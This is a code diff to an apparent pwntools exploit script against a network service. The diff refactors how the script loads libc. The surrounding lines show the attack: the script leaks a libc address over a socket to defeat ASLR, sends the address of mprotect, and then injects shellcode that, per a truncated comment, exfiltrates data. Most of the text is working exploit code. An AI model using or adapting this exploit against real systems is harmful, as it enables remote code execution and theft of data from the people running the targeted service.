@@ -17,7 +17,14 @@ except Exception:
 from pwn import context, ELF, p64
 
 context.log_level = "error"; context.arch = "amd64"
-LIBC = ELF(os.environ.get("V2_LIBC", "/tmp/radio_targets/libc_v2.so.6"), checksec=False)
+_libc_obj = None
+
+
+def _libc():
+    global _libc_obj
+    if _libc_obj is None:
+        _libc_obj = ELF(os.environ.get("V2_LIBC") or radio.ensure_libc(2), checksec=False)
+    return _libc_obj
 
 OFF_DEFAULT_ACTIVE = 0xa1390
 REV_MASK           = 0x9E3779B97F4A7C15
@@ -232,8 +239,8 @@ class V2:
         leak = _recvn(s, 8)
         if len(leak) < 8:
             raise RuntimeError("leak failed (%d)" % len(leak))
-        self.libc = struct.unpack("<Q", leak[:8])[0] - LIBC.symbols["write"]
-        s.sendall(p64(self.libc + LIBC.symbols["mprotect"]))
+        self.libc = struct.unpack("<Q", leak[:8])[0] - _libc().symbols["write"]
+        s.sendall(p64(self.libc + _libc().symbols["mprotect"]))
         time.sleep(0.4)
         s.sendall(shellcode)
         # magic byte lets the shellcode find our fd, then it exfiltrates the
